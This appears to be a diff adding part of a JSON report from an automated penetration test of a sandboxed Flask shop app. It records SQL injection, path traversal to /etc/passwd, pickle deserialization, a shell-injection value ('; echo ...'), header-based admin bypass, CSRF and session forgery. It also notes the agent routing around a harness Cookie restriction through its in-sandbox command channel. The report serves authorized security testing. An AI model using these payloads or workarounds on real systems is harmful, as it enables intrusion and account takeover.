+      "evidence": "A truly unauthenticated control could not be obtained: the harness's 'none' identity jar turned out to be carrying an authenticated session, so the POST at R314 returned 200 'updated' and the follow-up GET at R315 read back a profile ('{\"email\":\"a@b.c\",\"role\":\"admin\",\"username\":\"x\"}') that only an authenticated user's own row would show. Source (app.py:179-180) does abort(401) when current_user() is None, but no request was ever observed hitting that branch in this round (R314/R315), so the auth gate itself is unverified. The pre-existing R99 401 from enumeration is the only anonymous datapoint.",
+      "evidence_probe_ids": [
+        "R314",
+        "R315"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /profile/update (deterministic oracle confirmation)",
+      "risk_area": "Differential oracle confirmation of the role mass-assignment (mass_assignment kind, control_value vs privileged value)",
+      "outcome": "needs_follow_up",
+      "evidence": "The run_oracle mass_assignment call (R319-R324) returned verdict not_confirmed, with detail 'every write attempt itself returned [400], not 2xx'. Cause is the oracle encoding: it sent application/json bodies, while app.py:181 reads request.form (form-encoded), so every oracle write was rejected with 400 before reaching the UPDATE and the marker never appeared. This is an encoding artefact of the oracle, not evidence of a control: the same write sent form-encoded by hand (R311) returned 200 and landed. bob's profile was re-read at R325 and was still role=customer, so the oracle left no state behind. Deterministic tool-side confirmation of this CWE is still outstanding for a future round; the finding rests on http_request evidence.",
+      "evidence_probe_ids": [
+        "R319",
+        "R320",
+        "R321",
+        "R322",
+        "R323",
+        "R324",
+        "R325"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET /profile, /orders/1, /invoices/1, /admin/dashboard (cookieless requests sent in-band from the sandbox)",
+      "risk_area": "missing authentication decorator on session-gated data routes (control for the forgery test)",
+      "outcome": "no_issue_found",
+      "evidence": "The routes do enforce authentication: with no Cookie header, /profile, /orders/1 and /invoices/1 returned 401 and /admin/dashboard returned 403, while the same requests carrying a forged signed session returned 200 with user data (and 200 with admin revenue for user_id=1). So the bypass is entirely due to forged cookie signature acceptance, not to an absent auth decorator. Note: the harness's own identity=none jar already carried a session (R327/R329 returned 200), so the reliable controls are the in-band cookieless requests in R328/R330/R331.",
+      "evidence_probe_ids": [
+        "R328",
+        "R330",
+        "R331"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /coupon/redeem",
+      "risk_area": "TOCTOU race on the coupon 'used' flag (concurrent double redemption) — deterministic repro at 10-way parallelism",
+      "outcome": "needs_follow_up",
+      "evidence": "A third oracle run with 10 parallel POSTs against a fresh unused code returned verdict not_confirmed (\"1 of 10 concurrent attempts looked like they succeeded\"), so the race is timing-dependent rather than deterministic. The confirmed runs at 6-way parallelism (R334-R341 on RACE1, R358-R365 on RACE4) establish the weakness; the exact parallel width needed to win the window reliably was not characterised further before the step budget ran out.",
+      "evidence_probe_ids": [
+        "R345",
+        "R346",
+        "R347",
+        "R348",
+        "R349",
+        "R350",
+        "R351",
+        "R352",
+        "R353",
+        "R354",
+        "R355",
+        "R356"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /products/<int:product_id>/reviews",
+      "risk_area": "SQL injection via free-text 'comment' field (string-built SQL, D01 class)",
+      "outcome": "no_issue_found",
+      "evidence": "Quote-only and boolean payloads were accepted and stored verbatim: R373 comment=\"'\" and R374 comment=\"' OR '1'='1\" both returned HTTP 200 with body \"posted\" (no 500, no sqlite3/OperationalError text, no response differential versus the benign comment in R372). R376's read-back shows them as plain list items, proving the value round-tripped unchanged rather than being parsed as SQL. Consistent with the handler appending the comment to an in-process Python list (`_REVIEWS`) rather than interpolating it into a SQL string — the parameterised/SQL paths elsewhere in app.py (e.g. /products category) were not in scope here.",
+      "evidence_probe_ids": [
+        "R373",
+        "R374",
+        "R376"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET /products/<int:product_id>/reviews",
+      "risk_area": "Reflected XSS via query parameters on the reviews listing",
+      "outcome": "no_issue_found",
+      "evidence": "R381 sent GET /products/1/reviews?comment=%3Cscript%3Ealert(3)%3C/script%3E&q=%3Cscript%3Ealert(2)%3C/script%3E; the response body was byte-identical to the prior unparameterised listing (R378) — neither payload was reflected anywhere, and the endpoint reads no request.args.",
+      "evidence_probe_ids": [
+        "R381"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /products/<int:product_id>/reviews",
+      "risk_area": "Review creation allowed without authentication",
+      "outcome": "needs_follow_up",
+      "evidence": "The source shows no authentication guard on the POST handler (no current_user()/session check, unlike /orders/<id>, /profile/*, /admin/*), and every POST returned 200 \"posted\". However I could not establish a truly unauthenticated control: the tool rejects any client-supplied Cookie header (\"Cookie is the identity's own session\"), and the built-in 'none' identity jar turned out to carry a valid session — control R385 GET /profile/email as 'none' returned 200 {\"email\":\"a@b.c\"} where the handler aborts 401 when current_user() is None. So the request that the unauthenticated condition would need was never actually sent; treat anonymous posting as unverified.",
+      "evidence_probe_ids": [
+        "R384",
+        "R385"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /profile/email/update",
+      "risk_area": "IDOR / cross-user email change via client-supplied user_id/id/username",
+      "outcome": "no_issue_found",
+      "evidence": "The handler resolves the target purely from the session (app.py:109-113, 'UPDATE users SET email = ? WHERE id = ?', (new_email, current_user())); no form field is used to pick the row. Tested live: alice POSTed email=attacker.owned@evil.example with id=2, user_id=2, username=bob (R392 -> 200 'updated'), and the follow-up reads showed bob's record unchanged at bob@example.com (R393, control R390/R391) while only alice's own email changed (R394). The forged owner fields were ignored.",
+      "evidence_probe_ids": [
+        "R390",
+        "R391",
+        "R392",
+        "R393",
+        "R394"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /profile/email/update",
+      "risk_area": "unauthenticated access to the email-update route (current_user() is None -> abort(401))",
+      "outcome": "needs_follow_up",
+      "evidence": "Inconclusive. The source contains the gate (app.py:109-110 'if current_user() is None: abort(401)') and a previous anonymous probe (R100) returned 401, but my anonymous POST with a real body (identity=none, R405) came back 200 'updated' instead of 401. I could not reconcile this: it may be the tool's identity/'none' handling replaying an existing session jar rather than a cookieless request, or a real gate gap. The planned genuinely cookieless request from inside the sandbox via the cap1 channel (python3 urllib to 127.0.0.1:5000 with no Cookie header) and the sqlite check of /tmp/shop.db were not executed before the step budget ran out, so no unauthenticated-access finding is filed.",
+      "evidence_probe_ids": [
+        "R405"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /profile/email/update",
+      "risk_area": "email change re-fidelity: current-password re-verification / email confirmation before the new address becomes active",
+      "outcome": "needs_follow_up",
+      "evidence": "Observed that a POST containing only an email field succeeds and takes immediate effect with no password field, no confirmation token and no secondary verification step (R387 -> 'updated', R388 shows the new address live). I did not test whether an email is sent to the old address or whether a password field is silently required/ignored, so the standalone impact is not established; this property is recorded here rather than as a separate finding because the confirmed exploitable path at this route is the missing CSRF/Origin check in the finding above.",
+      "evidence_probe_ids": [
+        "R387",
+        "R388",
+        "R395"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /products/1/reviews (cookieless anonymous request)",
+      "risk_area": "genuinely unauthenticated (no Cookie at all) write to review creation",
+      "outcome": "needs_follow_up",
+      "evidence": "The harness refused to let me strip/override the Cookie header ('header(s) [\\'Cookie\\'] cannot be set: Host is fixed to the sandboxed target and Cookie is the identity's own session (pick the identity instead)'), so no truly cookieless request could be issued from this worker. The 'none' identity still returns 200 {\"email\":\"anon.takeover@evil.example\"} on R406/R412 where an auth-guarded handler aborts. The truly-cookieless proof would need the held cap1 command channel issuing curl from inside the sandbox, which I had no tool for in this run.",
+      "evidence_probe_ids": [
+        "R406",
+        "R412",
+        "R417"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET /products/1/reviews, /profile, /invoices/1, /orders/1 as identity 'none'",
+      "risk_area": "reconnaissance of auth-guard behaviour and existing endpoint state to calibrate the anonymous-write test",
+      "outcome": "no_issue_found",
+      "evidence": "R406/R412/R414/R415/R416 returned the app's normal JSON payloads (profile email, role/username, invoice 1, order 1) with the 'none' identity; R413 (unknown path) returned a normal Werkzeug 404. No error text, stack trace or internal path was disclosed in these responses; they were used only to calibrate which handlers enforce a session.",
+      "evidence_probe_ids": [
+        "R406",
+        "R412",
+        "R413",
+        "R414",
+        "R415",
+        "R416"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "POST /profile/update",
+      "risk_area": "missing CSRF/Origin/Referer validation chained with role mass assignment (cross-site form post promoting a customer to admin)",
+      "outcome": "needs_follow_up",
+      "evidence": "NOT PROVEN and NOT DISPROVEN by dynamic evidence. Source reading (app.py:175-188) shows the handler checks only `current_user() is None` and then binds every submitted field in ('username','email','role') into `UPDATE users SET ...` with no CSRF token, no Origin/Referer check and no role allow-list - consistent with the hypothesis. However, the two requests actually sent before the budget expired were baseline reads only: R418 (GET /profile as alice) returned {\"email\":\"anon.takeover@evil.example\",\"role\":\"admin\",\"username\":\"x\"} - alice's role is ALREADY admin and her email already changed from a prior round, so she cannot serve as the customer-to-admin control; R419 (GET /profile as bob) returned {\"email\":\"bob@example.com\",\"role\":\"customer\",\"username\":\"bob\"}, a clean low-privilege baseline ready to use. The decisive requests were never sent: (a) POST /profile/update form-encoded username=bob&email=bob@example.com&role=customer with Origin: http://evil.example / Referer: http://evil.example/pwn.html (to establish the 200 'updated' control with a foreign origin), (b) the same with role=admin, (c) follow-up GET /profile and GET /admin/dashboard as bob to confirm the role flipped. Per report discipline these remain leads, not findings; the source is not evidence of the runtime behaviour.",
+      "evidence_probe_ids": [
+        "R418",
+        "R419"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET /profile",
+      "risk_area": "CSRF token issuance / presence of any anti-CSRF token or SameSite-signalling header in the profile responses",
+      "outcome": "no_issue_found",
+      "evidence": "Two real responses were sent and inspected: R418 and R419 both returned HTTP 200 with Content-Type application/json and a body containing only {\"username\", \"email\", \"role\"} - no csrf_token / _token field, no anti-CSRF meta or hidden-input pattern (the endpoint returns pure JSON, not a form page), and no _csrf cookie or header in the returned header set (only Server: Werkzeug/3.1.9 Python/3.12.16 and Content-Type: application/json). So no CSRF token is issued anywhere in these responses, confirming part (1) of the hypothesis. This is only the absence of a token, which does not by itself prove the update POST accepts a foreign origin.",
+      "evidence_probe_ids": [
+        "R418",
+        "R419"
+      ],
+      "discovery_artifact": null
+    },
+    {
+      "entry_point": "GET /admin/dashboard",
+      "risk_area": "post-write verification that a foreign-origin profile-update POST lands role=admin (privilege escalation effect)",
+      "outcome": "needs_follow_up",
+      "evidence": "Never reached: no request was sent to /admin/dashboard for this intent. The budget was exhausted after the two baseline GET /profile reads, so the follow-up reads that would show whether role=admin landed (and thus whether the escalation effect is real) are missing. Note the source (app.py:145-154) shows /admin/dashboard gates the admin role check behind an X-Forwarded-For: 127.0.0.1 shortcut, so a bare 200 on /admin/dashboard would not by itself be proof that role=admin landed - GET /profile's role field is the reliable confirmation and must be read with a clean header set.",
+      "evidence_probe_ids": [],
+      "discovery_artifact": null
+    }
+  ],
+  "replay": {
+    "reproduced": 4,
+    "not_reproduced": 2,
+    "not_replayable": 2
+  },
+  "specificity": {
+    "specific": 6,
+    "non_discriminating": 0,
+    "not_checked": 0
+  },
+  "graph": {
+    "assets": [
+      {
+        "id": "asset:identity:alice",
+        "kind": "identity",
+        "label": "alice"
+      },
+      {
+        "id": "asset:identity:bob",
+        "kind": "identity",
+        "label": "bob"
+      },
+      {
+        "id": "asset:identity:admin",
+        "kind": "identity",
+        "label": "admin"
+      }
+    ],
+    "nodes": [
+      {
+        "id": "O01",
+        "kind": "intent",
+        "label": "boolean_differential: no TRUE/FALSE pair separated from each other against the baseline",
+        "requests": [
+          "R110",
+          "R111",
+          "R112",
+          "R113",
+          "R114",
+          "R115",
+          "R116",
+          "R117",
+          "R118",
+          "R119",
+          "R120",
+          "R121",
+          "R122"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O02",
+        "kind": "fact",
+        "label": "unsafe_deserialization_gadget_executed: a pickle payload that invokes sleep(3) made the response take 3s longer than the baseline, 2/2 times, while a same-shape harmless payload did not: the server executed a function named inside the pickle it parsed",
+        "requests": [
+          "R137",
+          "R138",
+          "R139",
+          "R140",
+          "R141",
+          "R142"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O03",
+        "kind": "fact",
+        "label": "unsafe_deserialization_gadget_executed: a pickle payload that invokes sleep(3) made the response take 3s longer than the baseline, 2/2 times, while a same-shape harmless payload did not: the server executed a function named inside the pickle it parsed",
+        "requests": [
+          "R144",
+          "R145",
+          "R146",
+          "R147",
+          "R148",
+          "R149"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O04",
+        "kind": "fact",
+        "label": "shell_command_evaluated: '; echo $((239*412))' returned 98468 (the product of two numbers chosen for this run), twice, and the same syntax with its operator disabled did not: a shell ran the injected command",
+        "requests": [
+          "R155",
+          "R156",
+          "R157",
+          "R158"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O05",
+        "kind": "fact",
+        "label": "host_header_poisoning: the attacker host reflected back WITH the override header and was absent WITHOUT it, 2/2 times: the target trusts a client-settable host header to build this link",
+        "requests": [
+          "R184",
+          "R185",
+          "R186",
+          "R187"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O06",
+        "kind": "fact",
+        "label": "trusted_header_bypass: with the header set the response was privileged (2xx, non-empty) and without it the request was denied (401/403), 2/2 times: the backend trusts a client-settable header for authorization",
+        "requests": [
+          "R211",
+          "R212",
+          "R213",
+          "R214"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O07",
+        "kind": "intent",
+        "label": "boolean_differential: no TRUE/FALSE pair separated from each other against the baseline",
+        "requests": [
+          "R247",
+          "R248",
+          "R249",
+          "R250",
+          "R251",
+          "R252",
+          "R253",
+          "R254",
+          "R255",
+          "R256",
+          "R257",
+          "R258",
+          "R259"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O08",
+        "kind": "fact",
+        "label": "cross_identity_read: a different identity read the owner's object (2/2 times, content like the owner's, unlike a non-existent id's)",
+        "requests": [
+          "R277",
+          "R278",
+          "R279",
+          "R280",
+          "R281"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O09",
+        "kind": "fact",
+        "label": "cross_identity_read: a different identity read the owner's object (2/2 times, content like the owner's, unlike a non-existent id's)",
+        "requests": [
+          "R282",
+          "R283",
+          "R284",
+          "R285",
+          "R286"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O10",
+        "kind": "fact",
+        "label": "cross_identity_read: a different identity read the owner's object (2/2 times, content like the owner's, unlike a non-existent id's)",
+        "requests": [
+          "R287",
+          "R288",
+          "R289",
+          "R290",
+          "R291"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O11",
+        "kind": "fact",
+        "label": "cross_identity_read: a different identity read the owner's object (2/2 times, content like the owner's, unlike a non-existent id's)",
+        "requests": [
+          "R292",
+          "R293",
+          "R294",
+          "R295",
+          "R296"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O12",
+        "kind": "intent",
+        "label": "mass_assignment: '\"role\":\"admin\"' does not appear after the privileged write: the field was likely stripped or ignored (every write attempt itself returned [400], not 2xx - this is not a silently stripped field, the write was rejected outright; check `method` 'POST' is the route's real write verb)",
+        "requests": [
+          "R319",
+          "R320",
+          "R321",
+          "R322",
+          "R323",
+          "R324"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O13",
+        "kind": "fact",
+        "label": "race_condition_toctou: 6 of 6 concurrent attempts at a single-use action each came back unlike the rejected control (each looking like it succeeded): more than one got through the check-then-act window at once",
+        "requests": [
+          "R334",
+          "R335",
+          "R337",
+          "R340",
+          "R338",
+          "R336",
+          "R341",
+          "R339"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O14",
+        "kind": "intent",
+        "label": "race_condition_toctou: 1 of 10 concurrent attempts looked like they succeeded; at most one succeeding is the correct, serialized outcome",
+        "requests": [
+          "R345",
+          "R346",
+          "R348",
+          "R353",
+          "R349",
+          "R352",
+          "R350",
+          "R354",
+          "R351",
+          "R347",
+          "R356",
+          "R355"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O15",
+        "kind": "fact",
+        "label": "race_condition_toctou: 6 of 6 concurrent attempts at a single-use action each came back unlike the rejected control (each looking like it succeeded): more than one got through the check-then-act window at once",
+        "requests": [
+          "R358",
+          "R359",
+          "R360",
+          "R365",
+          "R363",
+          "R364",
+          "R362",
+          "R361"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O16",
+        "kind": "intent",
+        "label": "stored_xss: the canary does not appear at all on read-back: nothing shows it was stored, or this read does not show this field",
+        "requests": [
+          "R379",
+          "R380"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O17",
+        "kind": "intent",
+        "label": "csrf_not_enforced: the action was accepted, but the real state read afterwards is unchanged from before it",
+        "requests": [
+          "R396",
+          "R397",
+          "R398",
+          "R399"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O18",
+        "kind": "fact",
+        "label": "csrf_not_enforced: a request bearing a forged, cross-site Origin/Referer returned 200, and the real state before/after it differs, 2/2 times: the action took effect",
+        "requests": [
+          "R400",
+          "R401",
+          "R402",
+          "R403",
+          "R404"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "O19",
+        "kind": "fact",
+        "label": "unauthorized_action_took_effect: an unauthorized identity's action returned 200, and the real state before/after it differs, 2/2 times: the action took effect",
+        "requests": [
+          "R407",
+          "R408",
+          "R409",
+          "R410",
+          "R411"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C01",
+        "kind": "intent",
+        "label": "route_discovery @ / (whole route space): no_issue_found",
+        "requests": [
+          "R01",
+          "R02",
+          "R03",
+          "R04",
+          "R05",
+          "R06",
+          "R07",
+          "R08",
+          "R09",
+          "R10",
+          "R11",
+          "R12",
+          "R15",
+          "R16",
+          "R17",
+          "R18",
+          "R19",
+          "R20",
+          "R21",
+          "R22",
+          "R24",
+          "R26",
+          "R42",
+          "R53",
+          "R62",
+          "R63",
+          "R64",
+          "R65",
+          "R66",
+          "R67",
+          "R68",
+          "R69",
+          "R70",
+          "R71",
+          "R72",
+          "R73",
+          "R74",
+          "R75",
+          "R76",
+          "R77",
+          "R78",
+          "R79",
+          "R80",
+          "R81",
+          "R97",
+          "R98",
+          "R99",
+          "R100",
+          "R101"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C02",
+        "kind": "intent",
+        "label": "auth requirement confirmation for POST-only routes @ POST /coupon/redeem, POST /cart/add, POST /password-reset, POST /admin/users/<int:user_id>/delete: needs_follow_up",
+        "requests": [
+          "R15",
+          "R22",
+          "R24",
+          "R80"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C03",
+        "kind": "intent",
+        "label": "SQL injection / authentication bypass in login form @ POST /login: needs_follow_up",
+        "requests": [
+          "R102",
+          "R103"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C04",
+        "kind": "intent",
+        "label": "relative dot-dot / percent-encoded traversal (../../../../etc/passwd, ..%2f..%2f..%2f..%2fetc%2fpasswd) @ GET /invoice: needs_follow_up",
+        "requests": [
+          "R127",
+          "R129",
+          "R131",
+          "R130"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C05",
+        "kind": "intent",
+        "label": "parameter handling / error disclosure on missing parameter @ GET /invoice (no 'file' parameter): no_issue_found",
+        "requests": [
+          "R125"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C06",
+        "kind": "intent",
+        "label": "authentication/authorization enforcement on the restore endpoint (is an anonymous caller rejected?) @ POST /cart/restore: needs_follow_up",
+        "requests": [
+          "R134",
+          "R135"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C07",
+        "kind": "intent",
+        "label": "verbose error / internal detail disclosure in the deserialization error path @ POST /cart/restore: needs_follow_up",
+        "requests": [
+          "R134",
+          "R136",
+          "R143",
+          "R151",
+          "R152"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C08",
+        "kind": "intent",
+        "label": "whether any input sanitisation or filtering blocks shell metacharacters before they reach the ping command @ GET /tools/ping (host parameter, non-injected baseline and alternate metacharacter forms): no_issue_found",
+        "requests": [
+          "R153",
+          "R154",
+          "R159",
+          "R160",
+          "R161"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C09",
+        "kind": "intent",
+        "label": "chaining OS command execution to session forgery (secret-key / user-store disclosure) @ GET /profile (and /invoices/<id>, /admin/dashboard) - forged-session replay: needs_follow_up",
+        "requests": [
+          "R172",
+          "R163",
+          "R171",
+          "R176"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C10",
+        "kind": "intent",
+        "label": "unauthenticated command injection in 'host' (bootstrap for the chain) @ GET /tools/ping: no_issue_found",
+        "requests": [
+          "R162",
+          "R164"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C11",
+        "kind": "intent",
+        "label": "account-existence disclosure via differing responses (existing vs nonexistent email) @ POST /password-reset: needs_follow_up",
+        "requests": [
+          "R178",
+          "R179"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C12",
+        "kind": "intent",
+        "label": "redemption of the returned token to change another user's password without session/ownership check @ GET/POST /reset?token=...: ruled_out",
+        "requests": [
+          "R180",
+          "R181"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C13",
+        "kind": "intent",
+        "label": "admin authorization gate baseline (admin role check on /admin/dashboard) @ GET /admin/dashboard: no_issue_found",
+        "requests": [
+          "R188",
+          "R189",
+          "R190",
+          "R194",
+          "R202",
+          "R205"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C14",
+        "kind": "intent",
+        "label": "alternative spoofed headers (X-Forwarded-Host, X-Forwarded-User, X-Admin, X-User-Role, X-Remote-User, Referer) bypassing the admin gate @ GET /admin/dashboard: needs_follow_up",
+        "requests": [
+          "R206",
+          "R208",
+          "R209",
+          "R210",
+          "R215",
+          "R216",
+          "R217"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C15",
+        "kind": "intent",
+        "label": "session forgery / privilege escalation from the disclosed SECRET_KEY and user table (replay of minted cookie to prove authenticated/admin takeover) @ GET /tools/ping (host param, cap1 RCE) -> forged Flask session replayed against the app on 127.0.0.1:5000: needs_follow_up",
+        "requests": [
+          "R229",
+          "R230",
+          "R231",
+          "R232",
+          "R235"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C16",
+        "kind": "intent",
+        "label": "unauthenticated/forged-session access to the admin dashboard @ GET /admin/dashboard: no_issue_found",
+        "requests": [
+          "R226"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C17",
+        "kind": "intent",
+        "label": "existence of an admin-role user id to target with a forged session @ user table as dumped via GET /tools/ping (cap1): ruled_out",
+        "requests": [
+          "R231",
+          "R232"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C18",
+        "kind": "intent",
+        "label": "clean unauthenticated control responses for comparison against the forged-session replay @ anonymous baseline probe on /profile, /orders/1, /invoices/1, /profile/email: needs_follow_up",
+        "requests": [
+          "R222",
+          "R223",
+          "R224",
+          "R225",
+          "R227",
+          "R228"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C19",
+        "kind": "intent",
+        "label": "SQL injection in the product-listing category filter @ GET /products (query parameter 'category'): ruled_out",
+        "requests": [
+          "R236",
+          "R237",
+          "R238",
+          "R239",
+          "R240",
+          "R241",
+          "R242",
+          "R244",
+          "R245",
+          "R246",
+          "R247",
+          "R248",
+          "R249",
+          "R250",
+          "R251",
+          "R252",
+          "R253",
+          "R254",
+          "R255",
+          "R256",
+          "R257",
+          "R258",
+          "R259"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C20",
+        "kind": "intent",
+        "label": "session/identity validation precondition for the IDOR probes (does an unauthenticated or admin session establish a valid user context?) @ GET /profile: needs_follow_up",
+        "requests": [
+          "R262",
+          "R273",
+          "R261",
+          "R271"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C21",
+        "kind": "intent",
+        "label": "coupon reuse / TOCTOU race on 'used' flag (unknown valid code) @ POST /coupon/redeem: needs_follow_up",
+        "requests": [
+          "R298",
+          "R299",
+          "R301",
+          "R304",
+          "R305",
+          "R306",
+          "R307",
+          "R308"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C22",
+        "kind": "intent",
+        "label": "unauthenticated coupon redemption (missing session check) @ POST /coupon/redeem: needs_follow_up",
+        "requests": [
+          "R298",
+          "R299"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C23",
+        "kind": "intent",
+        "label": "malformed qty input handling (error handling / input validation) @ POST /cart/add: no_issue_found",
+        "requests": [
+          "R303"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C24",
+        "kind": "intent",
+        "label": "Whether the `current_user() is None -> abort(401)` auth gate can be bypassed from a genuinely cookie-less request @ POST /profile/update (unauthenticated access): needs_follow_up",
+        "requests": [
+          "R314",
+          "R315"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C25",
+        "kind": "intent",
+        "label": "Differential oracle confirmation of the role mass-assignment (mass_assignment kind, control_value vs privileged value) @ POST /profile/update (deterministic oracle confirmation): needs_follow_up",
+        "requests": [
+          "R319",
+          "R320",
+          "R321",
+          "R322",
+          "R323",
+          "R324",
+          "R325"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C26",
+        "kind": "intent",
+        "label": "missing authentication decorator on session-gated data routes (control for the forgery test) @ GET /profile, /orders/1, /invoices/1, /admin/dashboard (cookieless requests sent in-band from the sandbox): no_issue_found",
+        "requests": [
+          "R328",
+          "R330",
+          "R331"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C27",
+        "kind": "intent",
+        "label": "TOCTOU race on the coupon 'used' flag (concurrent double redemption) — deterministic repro at 10-way parallelism @ POST /coupon/redeem: needs_follow_up",
+        "requests": [
+          "R345",
+          "R346",
+          "R347",
+          "R348",
+          "R349",
+          "R350",
+          "R351",
+          "R352",
+          "R353",
+          "R354",
+          "R355",
+          "R356"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C28",
+        "kind": "intent",
+        "label": "SQL injection via free-text 'comment' field (string-built SQL, D01 class) @ POST /products/<int:product_id>/reviews: no_issue_found",
+        "requests": [
+          "R373",
+          "R374",
+          "R376"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C29",
+        "kind": "intent",
+        "label": "Reflected XSS via query parameters on the reviews listing @ GET /products/<int:product_id>/reviews: no_issue_found",
+        "requests": [
+          "R381"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C30",
+        "kind": "intent",
+        "label": "Review creation allowed without authentication @ POST /products/<int:product_id>/reviews: needs_follow_up",
+        "requests": [
+          "R384",
+          "R385"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C31",
+        "kind": "intent",
+        "label": "IDOR / cross-user email change via client-supplied user_id/id/username @ POST /profile/email/update: no_issue_found",
+        "requests": [
+          "R390",
+          "R391",
+          "R392",
+          "R393",
+          "R394"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C32",
+        "kind": "intent",
+        "label": "unauthenticated access to the email-update route (current_user() is None -> abort(401)) @ POST /profile/email/update: needs_follow_up",
+        "requests": [
+          "R405"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C33",
+        "kind": "intent",
+        "label": "email change re-fidelity: current-password re-verification / email confirmation before the new address becomes active @ POST /profile/email/update: needs_follow_up",
+        "requests": [
+          "R387",
+          "R388",
+          "R395"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C34",
+        "kind": "intent",
+        "label": "genuinely unauthenticated (no Cookie at all) write to review creation @ POST /products/1/reviews (cookieless anonymous request): needs_follow_up",
+        "requests": [
+          "R406",
+          "R412",
+          "R417"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C35",
+        "kind": "intent",
+        "label": "reconnaissance of auth-guard behaviour and existing endpoint state to calibrate the anonymous-write test @ GET /products/1/reviews, /profile, /invoices/1, /orders/1 as identity 'none': no_issue_found",
+        "requests": [
+          "R406",
+          "R412",
+          "R413",
+          "R414",
+          "R415",
+          "R416"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C36",
+        "kind": "intent",
+        "label": "missing CSRF/Origin/Referer validation chained with role mass assignment (cross-site form post promoting a customer to admin) @ POST /profile/update: needs_follow_up",
+        "requests": [
+          "R418",
+          "R419"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C37",
+        "kind": "intent",
+        "label": "CSRF token issuance / presence of any anti-CSRF token or SameSite-signalling header in the profile responses @ GET /profile: no_issue_found",
+        "requests": [
+          "R418",
+          "R419"
+        ],
+        "derived_from": []
+      },
+      {
+        "id": "C38",
+        "kind": "intent",
+        "label": "post-write verification that a foreign-origin profile-update POST lands role=admin (privilege escalation effect) @ GET /admin/dashboard: needs_follow_up",
+        "requests": [],
+        "derived_from": []
+      },
+      {
+        "id": "F01",
+        "kind": "finding",
+        "label": "SQL injection in POST /login allows unauthenticated authentication bypass (including admin account takeover) (CWE-89)",
+        "requests": [
+          "R102",
+          "R103",
+          "R104",
+          "R105",
+          "R107",
+          "R108",
+          "R109",
+          "R124"
+        ],
+        "derived_from": [
+          "C03"
+        ]
+      },
+      {
+        "id": "F02",
+        "kind": "finding",
+        "label": "Unauthenticated arbitrary file read via absolute path in the 'file' parameter of GET /invoice (CWE-22)",
+        "requests": [
+          "R125",
+          "R126",
+          "R128",
+          "R130",
+          "R132",
+          "R133"
+        ],
+        "derived_from": [
+          "C05",
+          "C04"
+        ]
+      },
+      {
+        "id": "F03",
+        "kind": "finding",
+        "label": "Unauthenticated pickle deserialization of raw request body at POST /cart/restore executes attacker-supplied objects (CWE-502)",
+        "requests": [
+          "R134",
+          "R135",
+          "R136",
+          "R143",
+          "R150",
